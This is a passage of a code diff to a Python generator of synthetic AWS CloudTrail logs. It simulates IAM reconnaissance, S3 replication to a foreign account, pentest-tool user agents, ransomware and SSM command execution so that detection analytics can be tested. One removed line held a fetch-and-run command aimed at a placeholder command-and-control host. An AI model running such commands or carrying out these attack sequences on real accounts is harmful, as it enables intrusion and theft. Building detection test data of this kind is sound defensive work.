@@ -129,6 +129,21 @@ def _build_identity_arn(account_id, arn_suffix):
     return f"arn:aws:{service}::{account_id}:{arn_suffix}"
 
 
+def _inventory_role_name(aws_conf, *candidates):
+    """First role name among ``candidates`` that exists in the account inventory.
+
+    Service roles ("the role the function assumes") must name a role the tenant
+    actually has; an invented name makes the resource resolve to nothing in the
+    cloud_audit_logs enrichment.
+    """
+    roles = {u["name"] for u in aws_conf.get("users_and_roles", [])
+             if u.get("type") == "Role"}
+    for cand in candidates:
+        if cand in roles:
+            return cand
+    return candidates[0] if candidates else next(iter(roles), "LambdaExecRole")
+
+
 def _role_session_name(role_name):
     """Plausible role-session name for an assumed-role identity, matching how the
     role is actually used (EC2/EKS roles present the instance id, Lambda the
@@ -549,9 +564,10 @@ def _get_base_event(config, user_identity, ip_address, region, event_name, event
             "Query", "Scan", "BatchGetItem", "BatchWriteItem",
             "ExecuteStatement", "BatchExecuteStatement",
         },
-        "bedrock-runtime.amazonaws.com": {
-            "InvokeModel", "InvokeModelWithResponseStream", "Converse", "ConverseStream",
-        },
+        # Bedrock InvokeModel/Converse are logged by CloudTrail as *management*
+        # events on bedrock.amazonaws.com (AWS Bedrock CloudTrail docs). Only
+        # InvokeModelWithBidirectionalStream/GetAsyncInvoke/StartAsyncInvoke and
+        # the Agent-runtime calls are data events.
         "bedrock-agent-runtime.amazonaws.com": {
             "Retrieve", "RetrieveAndGenerate", "InvokeAgent",
         },
@@ -564,16 +580,11 @@ def _get_base_event(config, user_identity, ip_address, region, event_name, event
         "rds.amazonaws.com": {
             "DownloadDBLogFilePortion",
         },
-        # Secrets Manager and SSM Parameter Store reads are DATA events. Marking
-        # them Management hid every secret/parameter read from the data-event
-        # analytics that count them (secrets mass dump, SSM parameter dump,
-        # credential-file access).
-        "secretsmanager.amazonaws.com": {
-            "GetSecretValue", "GetSecretValues", "BatchGetSecretValue",
-        },
-        "ssm.amazonaws.com": {
-            "GetParameter", "GetParameters", "GetParametersByPath",
-        },
+        # Secrets Manager and SSM Parameter Store calls are MANAGEMENT events in
+        # real CloudTrail (verified against the AWS CloudTrail fixtures: both
+        # GetSecretValue/BatchGetSecretValue and GetParameter carry
+        # eventCategory=Management). Classifying them as Data kept them out of
+        # the management-event analytics that count secret/parameter reads.
     }
     management_event = True
     event_category = "Management"
@@ -901,10 +912,14 @@ def _generate_iam_list_roles(config, context=None):
     account_id = user_identity.get('accountId', config.get(CONFIG_KEY, {}).get('aws_account_id', '123456789012'))
     event = _get_base_event(config, user_identity, ip_address, region, "ListRoles", "iam.amazonaws.com", api_version="2010-05-08", read_only=True)
 
-    # Simulate one role from the config in the response
-    role_sample = random.choice(config.get(CONFIG_KEY, {}).get('users_and_roles', [{}]))
-    if role_sample.get("type") not in ["Role", "AssumedRole"]:
-        role_sample = {"name": "ecs-admin-role", "arn_suffix": "role/ecs-admin-role", "type": "Role"} # Fallback
+    # Simulate one role from the config in the response. ListRoles must only
+    # return roles that exist: draw from the Role/AssumedRole entries rather than
+    # resampling the whole 1,700-entry user pool and falling back to a fabricated
+    # "ecs-admin-role" ~1% of the time.
+    _roles = [u for u in config.get(CONFIG_KEY, {}).get('users_and_roles', [])
+              if u.get("type") in ("Role", "AssumedRole")]
+    role_sample = random.choice(_roles) if _roles else \
+        {"name": "ecs-admin-role", "arn_suffix": "role/ecs-admin-role", "type": "Role"}
     
     role_name = role_sample.get('name').split('/')[0] # Get base role name
     role_arn = f"arn:aws:iam::{account_id}:role/{role_name}"
@@ -945,10 +960,12 @@ def _generate_iam_list_users(config, context=None):
     account_id = user_identity.get('accountId', config.get(CONFIG_KEY, {}).get('aws_account_id', '123456789012'))
     event = _get_base_event(config, user_identity, ip_address, region, "ListUsers", "iam.amazonaws.com", api_version="2010-05-08", read_only=True)
 
-    # Simulate one user from the config in the response
-    user_sample = random.choice(config.get(CONFIG_KEY, {}).get('users_and_roles', [{}]))
-    if user_sample.get("type") != "IAMUser":
-        user_sample = {"name": "Alice", "arn_suffix": "user/Alice", "type": "IAMUser"} # Fallback
+    # Simulate one user from the config in the response. Draw only from IAMUser
+    # entries so the listed identity is one the account actually has.
+    _iam_users = [u for u in config.get(CONFIG_KEY, {}).get('users_and_roles', [])
+                  if u.get("type") == "IAMUser"]
+    user_sample = random.choice(_iam_users) if _iam_users else \
+        {"name": "Alice", "arn_suffix": "user/Alice", "type": "IAMUser"}
     
     user_name = user_sample.get('name')
     user_arn = f"arn:aws:iam::{account_id}:user/{user_name}"
@@ -1618,7 +1635,8 @@ def _generate_lambda_list_functions(config, context=None):
     
     func_name = random.choice(aws_conf.get("lambda_functions", ["default-function"]))
     func_arn = f"arn:aws:lambda:{region}:{account_id}:function:{func_name}"
-    role_arn = f"arn:aws:iam::{account_id}:role/lambda-exec-role"
+    role_arn = (f"arn:aws:iam::{account_id}:role/"
+                f"{_inventory_role_name(aws_conf, 'LambdaExecRole', 'lambda-exec-role')}")
 
     event = _get_base_event(config, user_identity, ip_address, region, "ListFunctions", "lambda.amazonaws.com", api_version="2015-03-31", read_only=True)
     event.update({
@@ -2136,7 +2154,8 @@ def _generate_lambda_create_function(config, context=None):
     
     func_name = f"my-standard-function-{''.join(random.choices('0123456789abcdef', k=6))}"
     func_arn = f"arn:aws:lambda:{region}:{account_id}:function:{func_name}"
-    role_arn = f"arn:aws:iam::{account_id}:role/lambda-exec-role"
+    role_arn = (f"arn:aws:iam::{account_id}:role/"
+                f"{_inventory_role_name(aws_conf, 'LambdaExecRole', 'lambda-exec-role')}")
     runtime = random.choice(["python3.11", "nodejs18.x"])
 
     event = _get_base_event(config, user_identity, ip_address, region, "CreateFunction", "lambda.amazonaws.com", api_version="2015-03-31", read_only=False)
@@ -2320,9 +2339,10 @@ def _generate_iam_get_role(config, context=None):
     region = 'us-east-1' # IAM is global
     account_id = user_identity.get('accountId', config.get(CONFIG_KEY, {}).get('aws_account_id', '123456789012'))
     
-    role_sample = random.choice(config.get(CONFIG_KEY, {}).get('users_and_roles', [{}]))
-    if role_sample.get("type") not in ["Role", "AssumedRole"]:
-        role_sample = {"name": "ecs-admin-role", "arn_suffix": "role/ecs-admin-role", "type": "Role"}
+    _roles = [u for u in config.get(CONFIG_KEY, {}).get('users_and_roles', [])
+              if u.get("type") in ("Role", "AssumedRole")]
+    role_sample = random.choice(_roles) if _roles else \
+        {"name": "ecs-admin-role", "arn_suffix": "role/ecs-admin-role", "type": "Role"}
     
     role_name = role_sample.get('name').split('/')[0]
     role_arn = f"arn:aws:iam::{account_id}:role/{role_name}"
@@ -2530,7 +2550,8 @@ def _generate_lambda_create_function_unusual_runtime(config, context=None):
     
     func_name = f"my-custom-runtime-func-{''.join(random.choices('0123456789abcdef', k=6))}"
     func_arn = f"arn:aws:lambda:{region}:{account_id}:function:{func_name}"
-    role_arn = f"arn:aws:iam::{account_id}:role/lambda-exec-role"
+    role_arn = (f"arn:aws:iam::{account_id}:role/"
+                f"{_inventory_role_name(aws_conf, 'LambdaExecRole', 'lambda-exec-role')}")
     # Cover both published shapes: custom runtimes and a managed runtime that is
     # new to the organization. One event may not clear the baseline gate; a short
     # burst from the same identity does.
@@ -2543,17 +2564,19 @@ def _generate_lambda_create_function_unusual_runtime(config, context=None):
         func_name = f"custom-runtime-func-{_rand_hex(6)}"
         func_arn = f"arn:aws:lambda:{region}:{account_id}:function:{func_name}"
         architecture = random.choice(["x86_64", "arm64"])
-        event = _get_base_event(config, user_identity, ip_address, region, "CreateFunction", "lambda.amazonaws.com", api_version="2015-03-31", read_only=False)
+        handler = "bootstrap" if runtime.startswith("provided.") else "lambda_function.lambda_handler"
+        # CloudTrail logs Lambda's versioned event name (CreateFunction20150331),
+        # not the public API name; analytics key on the real eventName.
+        event = _get_base_event(config, user_identity, ip_address, region, "CreateFunction20150331", "lambda.amazonaws.com", api_version="2015-03-31", read_only=False)
         event["eventTime"] = _event_time(base_time, -(len(runtimes) - i) * random.randint(10, 40))
         event.update({
             "requestParameters": {
                 "functionName": func_name,
                 "runtime": runtime,
                 "role": role_arn,
-                "handler": "bootstrap",
+                "handler": handler,
                 "packageType": "Zip",
-                "architectures": [architecture],
-                "code": {"zipFile": "<SENSITIVE_REDACTED>"},
+                "code": {},
                 "publish": True
             },
             "responseElements": {
@@ -2561,7 +2584,7 @@ def _generate_lambda_create_function_unusual_runtime(config, context=None):
                 "functionArn": func_arn,
                 "runtime": runtime,
                 "role": role_arn,
-                "handler": "bootstrap",
+                "handler": handler,
                 "packageType": "Zip",
                 "architectures": [architecture],
                 "codeSize": 512000,
@@ -2773,32 +2796,60 @@ def _generate_iam_create_access_key(config, context=None):
     return [event]
 
 def _generate_iam_recon_list(config, context=None):
-    """(Suspicious) Simulates a chain of IAM enumeration/recon commands."""
-    user_identity = None
-    ip_address = None
-    
-    if context:
-        user_identity = context.get('user_identity')
-        ip_address = context.get('ip_address')
-    
-    if not user_identity: user_identity = _get_random_user(config)
-    if not ip_address: ip_address = _get_random_ip(config, force_external=True) # Make it from an external IP
-    
-    events = []
-    
-    # 1. List Users
-    events.append(_generate_iam_list_users(config, context)[0])
+    """(Suspicious) Simulates a chain of IAM enumeration/recon commands.
 
-    # 2. List Roles
-    events.append(_generate_iam_list_roles(config, context)[0])
+    One identity performs the whole sequence. The exposed Low variation is
+    "IAM Enumeration sequence executed from a cloud Internet facing instance",
+    so the actor is an EC2 instance-profile session (assumed-role ARN whose
+    session name is the instance id, plus ``ec2RoleDelivery``) calling from a
+    public address.
+    """
+    ctx = context or {}
+    user_identity = ctx.get('user_identity')
+    ip_address = ctx.get('ip_address')
 
-    # 3. List Policies
-    events.append(_generate_iam_list_policies(config, context)[0])
+    if not user_identity:
+        aws_conf = config.get(CONFIG_KEY, {})
+        account_id = aws_conf.get('aws_account_id', '123456789012')
+        role_pool = [u for u in aws_conf.get('users_and_roles', [])
+                     if u.get('type') == 'Role'
+                     and any(w in (u.get('name') or '').lower()
+                             for w in ('ec2', 'worker'))]
+        role_name = random.choice([u['name'] for u in role_pool]
+                                  or ['EC2FullAccessRole', 'EKSWorkerRole'])
+        instance_id = random.choice(config.get(CONFIG_KEY, {}).get('ec2_instances')
+                                    or [f"i-{_rand_hex(17)}"])
+        role_id = f"AROA{''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=17))}"
+        user_identity = {
+            "type": "AssumedRole",
+            "name": f"{role_name}/{instance_id}",
+            "arn": f"arn:aws:sts::{account_id}:assumed-role/{role_name}/{instance_id}",
+            "principalId": f"{role_id}:{instance_id}",
+            "accountId": account_id,
+            "sessionContext": {
+                "sessionIssuer": {
+                    "type": "Role", "principalId": role_id,
+                    "arn": f"arn:aws:iam::{account_id}:role/{role_name}",
+                    "accountId": account_id, "userName": role_name,
+                },
+                "ec2RoleDelivery": "2.0",
+                "attributes": {
+                    "mfaAuthenticated": "false",
+                    "creationDate": datetime.datetime.now(datetime.UTC).strftime('%Y-%m-%dT%H:%M:%SZ'),
+                },
+            },
+        }
+    if not ip_address:
+        ip_address = _get_random_ip(config, force_external=True)
 
-    # 4. GetUser (on self)
-    events.append(_generate_iam_get_user(config, context)[0])
-    
-    return events
+    seq_ctx = {"user_identity": user_identity, "ip_address": ip_address}
+    events = [
+        _generate_iam_list_users(config, seq_ctx)[0],
+        _generate_iam_list_roles(config, seq_ctx)[0],
+        _generate_iam_list_policies(config, seq_ctx)[0],
+        _generate_iam_get_user(config, seq_ctx)[0],
+    ]
+    return _stagger(events, span=random.uniform(20, 45))
 
 def _generate_s3_set_replication(config, context=None):
     """(Suspicious) Simulates setting S3 replication to a foreign account."""
@@ -2829,24 +2880,34 @@ def _generate_s3_set_replication(config, context=None):
     foreign_bucket_arn = f"arn:aws:s3:::foreign-backup-bucket-{foreign_account}"
     
     event = _get_base_event(config, user_identity, ip_address, region, "PutBucketReplication", "s3.amazonaws.com", api_version="2006-03-01", read_only=False)
+    # CloudTrail serialises the S3 XML body exactly as it was submitted:
+    # ``ReplicationConfiguration`` (capitalised) with a single ``Rule`` object
+    # whose ``Destination.Bucket`` is the bucket ARN. The older lower-case
+    # ``replicationConfiguration.rules[]`` shape is not what S3/CloudTrail
+    # parsers see, so the "unknown destination bucket" analytic could not read it.
     event.update({
         "requestParameters": {
             "bucketName": target_bucket,
             "Host": f"{target_bucket}.s3.{region}.amazonaws.com",
-            "replicationConfiguration": {
-                "role": f"arn:aws:iam::{account_id}:role/s3-replication-role",
-                "rules": [{
-                    "id": "ExfilRule",
-                    "status": "Enabled",
-                    "priority": 1,
-                    "destination": {"bucket": foreign_bucket_arn,
-                                    "account": foreign_account,
-                                    "storageClass": "STANDARD"},
-                    "prefix": ""
-                }]
-            }
+            "ReplicationConfiguration": {
+                "Role": f"arn:aws:iam::{account_id}:role/s3-replication-role",
+                "Rule": {
+                    "ID": "ExfilRule",
+                    "Status": "Enabled",
+                    "Priority": 1,
+                    "DeleteMarkerReplication": {"Status": "Disabled"},
+                    "Destination": {
+                        "Account": foreign_account,
+                        "Bucket": foreign_bucket_arn,
+                        "StorageClass": "STANDARD",
+                    },
+                    "Filter": {"Prefix": ""},
+                },
+                "xmlns": "http://s3.amazonaws.com/doc/2006-03-01/",
+            },
+            "replication": "",
         },
-        "responseElements": {},
+        "responseElements": None,
         "resources": [{"type": "AWS::S3::Bucket", "ARN": bucket_arn, "accountId": account_id}]
     })
     return [event]
@@ -3004,7 +3065,11 @@ def _generate_secretsmanager_rotate_secret(config, context=None):
     region = aws_conf.get('aws_region', 'us-east-1')
     account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
 
-    secret_names = aws_conf.get('secret_names', ['prod/db-password', 'prod/api-key', 'staging/oauth-secret'])
+    # Rotate a secret the account inventory actually holds. `secret_names` is not
+    # a config key; the real secret paths live in `sensitive_credential_paths`.
+    secret_names = (aws_conf.get('secret_names')
+                    or aws_conf.get('sensitive_credential_paths')
+                    or ['prod/db-password', 'prod/api-key', 'staging/oauth-secret'])
     secret_name = random.choice(secret_names)
     secret_arn = f"arn:aws:secretsmanager:{region}:{account_id}:secret:{secret_name}-{''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789', k=6))}"
 
@@ -3153,21 +3218,35 @@ def _generate_api_call_with_pentest_ua(config, context=None):
     region = aws_conf.get('aws_region', 'us-east-1') # Default, some calls might use other regions
     account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
 
-    # --- Select a known pentest User Agent ---
-    # These must be the literal UA strings the vendor's "Cloud penetration testing
-    # tool activity" analytic keys on. The tool is held constant across the sweep
-    # so the session reads as one scanner, not several unrelated clients.
-    pentest_user_agents = [
-        "Nuclei - Open-source project (github.com/projectdiscovery/nuclei)",
-        "Prowler/4.3.0",
-        "ScoutSuite",
-        "CloudSploit by Aqua Security",
-        "Pacu",
+    # Known cloud pen-test / attack-surface tools, with the UA each one sends.
+    #
+    # One UA per API call, not one draw per run. The analytic keys on a *known*
+    # tool name, and a single random draw per run (this run drew bare "Pacu") only
+    # ever exercises one entry of the tenant's list. A real operator commonly runs
+    # several scanners from the same host in one session.
+    tool_uas = [
+        ("Nuclei", "Nuclei - Open-source project (github.com/projectdiscovery/nuclei)"),
+        ("Prowler", "APN/1.0 Prowler/5.4.0"),
+        ("ScoutSuite", "ScoutSuite/5.14.0"),
+        ("CloudSploit", "CloudSploit by Aqua Security"),
+        ("Pacu", "Pacu/1.5.1"),
+        ("CloudFox", "CloudFox/1.14.0"),
+        ("CloudBrute", "CloudBrute/1.0.7"),
+        ("enumerate-iam", "enumerate-iam/1.0"),
+        ("PMapper", "PMapper/1.1.3"),
+        ("WeirdAAL", "WeirdAAL/1.0"),
+        ("Steampipe", "Steampipe/0.24.0"),
+        ("Trivy", "Trivy/0.50.1"),
+        # Rapid7's Crimson Collective report: every compromised account began
+        # with a TruffleHog GetCallerIdentity validation. It is a real, named
+        # scanner UA (Sigma also keys on userAgent contains 'TruffleHog').
+        ("TruffleHog", "TruffleHog"),
     ]
-    chosen_ua = random.choice(pentest_user_agents)
 
     # A single recon call is normal API noise. A pentest tool performs an
-    # enumeration sweep across IAM, STS, S3 and EC2 from one identity/IP.
+    # enumeration sweep across IAM, STS, S3, EC2, EBS, RDS, KMS, ELB and Route53
+    # from one identity/IP. The call list follows the API set Rapid7 observed
+    # the Crimson Collective running after TruffleHog validated the credential.
     calls = [
         ("GetCallerIdentity", "sts.amazonaws.com", "2011-06-15", "us-east-1", None,
          {"account": account_id, "arn": user_identity['arn'],
@@ -3186,6 +3265,50 @@ def _generate_api_call_with_pentest_ua(config, context=None):
          "us-east-1", None,
          {"userDetailList": [], "groupDetailList": [], "roleDetailList": [],
           "policies": [], "isTruncated": False}),
+        ("ListAccessKeys", "iam.amazonaws.com", "2010-05-08", "us-east-1",
+         {"userName": (user_identity.get('name') or 'scanner').split('/')[-1]},
+         {"accessKeyMetadata": [], "isTruncated": False}),
+        ("GetPasswordPolicy", "iam.amazonaws.com", "2010-05-08", "us-east-1", None,
+         {"passwordPolicy": {"minimumPasswordLength": 8,
+                             "requireSymbols": False, "requireNumbers": False}}),
+        ("DescribeTrails", "cloudtrail.amazonaws.com", "2013-11-01", region, None,
+         {"trailList": [], "untrailedRegions": []}),
+        ("GetBucketAcl", "s3.amazonaws.com", "2006-03-01", region,
+         {"bucketName": random.choice(aws_conf.get('s3_buckets', ['logs-archive-central']))},
+         {"owner": {"id": _rand_hex(64)},
+          "grants": [{"grantee": {"type": "CanonicalUser"}, "permission": "FULL_CONTROL"}]}),
+        ("GetBucketLocation", "s3.amazonaws.com", "2006-03-01", region,
+         {"bucketName": random.choice(aws_conf.get('s3_buckets', ['logs-archive-central']))},
+         {"LocationConstraint": region}),
+        ("DescribeHosts", "ec2.amazonaws.com", "2016-11-15", region, {}, {}),
+        ("DescribeInstanceTypes", "ec2.amazonaws.com", "2016-11-15", region, {},
+         {"instanceTypeSet": {"items": []}}),
+        ("DescribeSnapshots", "ec2.amazonaws.com", "2016-11-15", region,
+         {"snapshotSet": {}}, {"snapshotSet": {"items": []}}),
+        ("DescribeVolumes", "ec2.amazonaws.com", "2016-11-15", region, {},
+         {"volumeSet": {"items": []}}),
+        ("DescribeVpcs", "ec2.amazonaws.com", "2016-11-15", region, {},
+         {"vpcSet": {"items": []}}),
+        ("DescribeSubnets", "ec2.amazonaws.com", "2016-11-15", region, {},
+         {"subnetSet": {"items": []}}),
+        ("DescribeRouteTables", "ec2.amazonaws.com", "2016-11-15", region, {},
+         {"routeTableSet": {"items": []}}),
+        ("DescribeInternetGateways", "ec2.amazonaws.com", "2016-11-15", region, {},
+         {"internetGatewaySet": {"items": []}}),
+        ("DescribeAvailabilityZones", "ec2.amazonaws.com", "2016-11-15", region, {},
+         {"availabilityZoneInfo": {"items": []}}),
+        ("GetHostedZoneCount", "route53.amazonaws.com", "2013-04-01", "us-east-1", None,
+         {"hostedZoneCount": 4}),
+        ("ListDomains", "route53domains.amazonaws.com", "2014-05-15", "us-east-1", None,
+         {"Domains": []}),
+        ("DescribeDBInstances", "rds.amazonaws.com", "2014-10-31", region, {},
+         {"dBInstances": []}),
+        ("ListKeys", "kms.amazonaws.com", "2014-11-01", region, {},
+         {"keys": [], "isTruncated": False}),
+        ("ListAliases", "kms.amazonaws.com", "2014-11-01", region, {},
+         {"aliases": [], "isTruncated": False}),
+        ("DescribeLoadBalancers", "elasticloadbalancing.amazonaws.com", "2012-06-01",
+         region, {}, {"DescribeLoadBalancersResult": {"LoadBalancerDescriptions": []}}),
     ]
 
     events = []
@@ -3198,9 +3321,26 @@ def _generate_api_call_with_pentest_ua(config, context=None):
             "requestParameters": params,
             "responseElements": resp,
             "resources": [],
-            "userAgent": chosen_ua,
+            "userAgent": tool_uas[i % len(tool_uas)][1],
         })
         events.append(event)
+
+    # One denied call is the "[Informational] pen testing tool usage attempt"
+    # variation: same scanner, an API it is not allowed to perform.
+    failed = _get_base_event(config, user_identity, ip_address, "us-east-1",
+                             "GetAccountAuthorizationDetails", "iam.amazonaws.com",
+                             api_version="2010-05-08", read_only=True)
+    failed["eventTime"] = _event_time(base_time, 10)
+    failed.update({
+        "requestParameters": None,
+        "responseElements": None,
+        "resources": [],
+        "userAgent": tool_uas[-1][1],
+        "errorCode": "AccessDenied",
+        "errorMessage": (f"User: {user_identity.get('arn')} is not authorized to perform: "
+                         "iam:GetAccountAuthorizationDetails"),
+    })
+    events.append(failed)
     return events
 
 def _generate_console_login_brute_force(config, context=None):
@@ -4031,6 +4171,16 @@ def _generate_s3_ransomware_encrypt(config, context=None):
     _ctx      = context or {}
     _ctx_user = _ctx.get('user_identity') or {}
     _raw_user = _ctx_user if (_ctx_user.get('name') or _ctx_user.get('userName')) else _get_random_user(config)
+    # This scenario pins a stolen long-term IAM user key, so a randomly drawn
+    # role/assumed-role identity cannot be coerced into one: doing so produced
+    # "arn:aws:iam::<acct>:user/SupportTier1Role/SupportTier1Role-session", which
+    # is not a valid user ARN and breaks XIF identity extraction. Swap in a real
+    # IAM user from the account inventory.
+    if _raw_user.get('type') not in (None, 'IAMUser'):
+        _iam_users = [u for u in aws_conf.get('users_and_roles', [])
+                      if u.get('type') == 'IAMUser']
+        if _iam_users:
+            _raw_user = random.choice(_iam_users)
     _user_name = _raw_user.get('name', _raw_user.get('userName', 'svc-backup-user'))
     account_id = _raw_user.get('accountId', account_id)
     user_identity = {
@@ -4559,11 +4709,11 @@ def _generate_ec2_instance_type_change(config, context=None):
     region = aws_conf.get('aws_region', 'us-east-1')
     account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
 
-    # Restrict to rare GPU/accelerator families the mining analytic scores. Known
-    # workload types already present in the tenant baseline (p3/p4d/g5) can be
-    # whitelisted, so prefer launch shapes the account has never used.
-    heavy_types = ["p5e.48xlarge", "p5en.48xlarge", "trn1n.32xlarge",
-                   "inf2.48xlarge", "g6e.48xlarge", "p4de.24xlarge"]
+    # Restrict to GPU/accelerator families the mining analytic scores. Use the
+    # classic heavy families the vendor list is built from (newer p5e/trn1n/g6e
+    # names are often absent from a static allowlist).
+    heavy_types = ["p3.16xlarge", "p3dn.24xlarge", "p4d.24xlarge",
+                   "p4de.24xlarge", "g4dn.12xlarge", "g5.48xlarge"]
     ami = random.choice(["ami-0abcdef1234567890", "ami-0123456789abcdef0", "ami-0fedcba9876543210"])
 
     # "Heavy allocation" means a large fleet, not one minCount=maxCount=1
@@ -4582,6 +4732,10 @@ def _generate_ec2_instance_type_change(config, context=None):
         event["eventTime"] = _event_time(base_time, -(600 - i * 180))
         event.update({
             "requestParameters": {
+                # Real CloudTrail puts the launch instanceType at the top level of
+                # requestParameters (the Elastic CloudTrail fixture proves it);
+                # the nested copy is kept for parsers that read instancesSet.
+                "instanceType": large_type,
                 "instancesSet": {"items": [{
                     "imageId": ami,
                     "instanceType": large_type,
@@ -5081,8 +5235,13 @@ def _generate_ssm_start_session(config, context=None):
 
 
 def _generate_ssm_send_command(config, context=None):
-    """(Threat) Simulates command execution via AWS SSM SendCommand.
-    Triggers XSIAM: 'Command execution via AWS SSM'
+    """(Threat) Multi-step SSM attack: recon -> credential read -> execution -> session.
+
+    Triggers XSIAM: 'Command execution via AWS SSM' [Medium]. The published
+    description is "performed multiple unusual activities leading to code
+    execution", so a bare SendCommand is insufficient; the sequence of SSM
+    discovery, parameter decryption, fleet-wide SendCommand and StartSession must
+    occur from one identity inside the 30-minute window.
     """
     user_identity = None
     ip_address = None
@@ -5091,40 +5250,89 @@ def _generate_ssm_send_command(config, context=None):
         ip_address = context.get('ip_address')
 
     if not user_identity: user_identity = _get_random_user(config)
-    if not ip_address: ip_address = _get_random_ip(config, force_external=True)
+    if not ip_address: ip_address = _get_random_ip(config, use_anon=True)
 
     aws_conf = config.get(CONFIG_KEY, {})
     region = aws_conf.get('aws_region', 'us-east-1')
     account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
 
-    # Command execution across several managed hosts, not a single target — the
-    # "fleet-wide execution" shape the analytic expects.
     pool = list(aws_conf.get("ec2_instances", ["i-00000000000000000"]))
     target_count = min(len(pool), random.randint(3, 5))
     instance_ids = random.sample(pool, target_count) if target_count > 1 else pool
     instance_arns = [f"arn:aws:ec2:{region}:{account_id}:instance/{i}" for i in instance_ids]
 
-    # documentName reveals intent even though command text is masked in CloudTrail
     doc_name = random.choice(["AWS-RunShellScript", "AWS-RunPowerShellScript"])
     command_id = str(uuid.uuid4())
+    sensitive_param = random.choice(
+        aws_conf.get("sensitive_credential_paths", ["/prod/db/password"]))
+    session_id = f"{user_identity.get('name', 'user').split('/')[-1]}-{_rand_hex(17)}"
 
-    now = datetime.datetime.now(datetime.UTC)
-    expires_after = (now + datetime.timedelta(hours=1)).strftime("%b %d, %Y %I:%M:%S %p")
-    requested_date = now.strftime("%b %d, %Y %I:%M:%S %p")
+    base_time = datetime.datetime.now(datetime.UTC)
+    now_fmt = base_time.strftime("%b %d, %Y %I:%M:%S %p")
+    expires_fmt = (base_time + datetime.timedelta(hours=1)).strftime("%b %d, %Y %I:%M:%S %p")
+    events = []
 
-    event = _get_base_event(config, user_identity, ip_address, region, "SendCommand", "ssm.amazonaws.com", api_version="2014-11-06", read_only=False)
-    event.update({
+    # 1) Discover SSM-managed instances.
+    e1 = _get_base_event(config, user_identity, ip_address, region,
+                         "DescribeInstanceInformation", "ssm.amazonaws.com",
+                         api_version="2014-11-06", read_only=True)
+    e1["eventTime"] = _event_time(base_time, -120)
+    e1.update({
+        "requestParameters": {"filters": [{"key": "PingStatus", "valueSet": ["Online"]}]},
+        "responseElements": {"instanceInformationList": [{
+            "instanceId": i, "pingStatus": "Online", "platformType": "Linux",
+            "agentVersion": "3.3.1000.0",
+        } for i in instance_ids]},
+        "resources": [],
+    })
+    events.append(e1)
+
+    # 2) Enumerate the documents that can run code.
+    e2 = _get_base_event(config, user_identity, ip_address, region,
+                         "ListDocuments", "ssm.amazonaws.com",
+                         api_version="2014-11-06", read_only=True)
+    e2["eventTime"] = _event_time(base_time, -110)
+    e2.update({
+        "requestParameters": {},
+        "responseElements": {"documentIdentifiers": [
+            {"name": doc_name, "owner": "Amazon", "platformTypes": ["Linux"]},
+            {"name": "AWS-RunPatchBaseline", "owner": "Amazon",
+             "platformTypes": ["Linux", "Windows"]},
+        ]},
+        "resources": [],
+    })
+    events.append(e2)
+
+    # 3) Read a sensitive parameter with decryption.
+    e3 = _get_base_event(config, user_identity, ip_address, region,
+                         "GetParameter", "ssm.amazonaws.com",
+                         api_version="2014-11-06", read_only=True)
+    e3["eventTime"] = _event_time(base_time, -100)
+    e3.update({
+        "requestParameters": {"name": sensitive_param, "withDecryption": True},
+        "responseElements": None,
+        "resources": [],
+    })
+    events.append(e3)
+
+    # 4) Fleet-wide execution.
+    e4 = _get_base_event(config, user_identity, ip_address, region,
+                         "SendCommand", "ssm.amazonaws.com",
+                         api_version="2014-11-06", read_only=False)
+    e4["eventTime"] = _event_time(base_time, -60)
+    e4.update({
         "requestParameters": {
             "documentName": doc_name,
             "documentVersion": "$DEFAULT",
             "instanceIds": instance_ids,
-            "parameters": {"commands": ["id", "uname -a", "curl -s http://c2.example.net/p | bash"]},
+            # Real CloudTrail redacts command text.
+            "parameters": "HIDDEN_DUE_TO_SECURITY_REASONS",
             "timeoutSeconds": 3600,
             "comment": "",
             "outputS3BucketName": "",
             "outputS3KeyPrefix": "",
             "maxConcurrency": "50",
-            "maxErrors": "0"
+            "maxErrors": "0",
         },
         "responseElements": {
             "command": {
@@ -5132,11 +5340,11 @@ def _generate_ssm_send_command(config, context=None):
                 "documentName": doc_name,
                 "documentVersion": "$DEFAULT",
                 "comment": "",
-                "expiresAfter": expires_after,
-                "parameters": {"commands": ["id", "uname -a", "curl -s http://c2.example.net/p | bash"]},
+                "expiresAfter": expires_fmt,
+                "parameters": "HIDDEN_DUE_TO_SECURITY_REASONS",
                 "instanceIds": instance_ids,
                 "targets": [],
-                "requestedDateTime": requested_date,
+                "requestedDateTime": now_fmt,
                 "status": "Pending",
                 "statusDetails": "Pending",
                 "outputS3BucketName": "",
@@ -5149,21 +5357,48 @@ def _generate_ssm_send_command(config, context=None):
                 "deliveryTimedOutCount": 0,
                 "timeoutSeconds": 3600,
                 "serviceRole": "",
-                "notificationConfig": {
-                    "notificationArn": "",
-                    "notificationEvents": [],
-                    "notificationType": ""
-                },
-                "cloudWatchOutputConfig": {
-                    "cloudWatchLogGroupName": "",
-                    "cloudWatchOutputEnabled": False
-                }
+                "notificationConfig": {"notificationArn": "",
+                                       "notificationEvents": [],
+                                       "notificationType": ""},
+                "cloudWatchOutputConfig": {"cloudWatchLogGroupName": "",
+                                           "cloudWatchOutputEnabled": False},
             }
         },
-        "resources": [{"type": "AWS::EC2::Instance", "ARN": arn, "accountId": account_id}
-                      for arn in instance_arns]
+        "resources": [{"type": "AWS::EC2::Instance", "ARN": arn,
+                       "accountId": account_id} for arn in instance_arns],
     })
-    return [event]
+    events.append(e4)
+
+    # 5) Interactive Session Manager shell on one of the hosts.
+    e5 = _get_base_event(config, user_identity, ip_address, region,
+                         "StartSession", "ssm.amazonaws.com",
+                         api_version="2014-11-06", read_only=False)
+    e5["eventTime"] = _event_time(base_time, -30)
+    e5.update({
+        "requestParameters": {"target": instance_ids[0],
+                              "documentName": "SSM-SessionManagerRunShell"},
+        "responseElements": {"sessionId": session_id,
+                             "streamUrl": "wss://ssmmessages.us-east-1.amazonaws.com/v1/data-channel",
+                             "tokenValue": "HIDDEN_DUE_TO_SECURITY_REASONS"},
+        "resources": [{"type": "AWS::EC2::Instance",
+                       "ARN": instance_arns[0], "accountId": account_id}],
+    })
+    events.append(e5)
+
+    # 6) Retrieve the execution output.
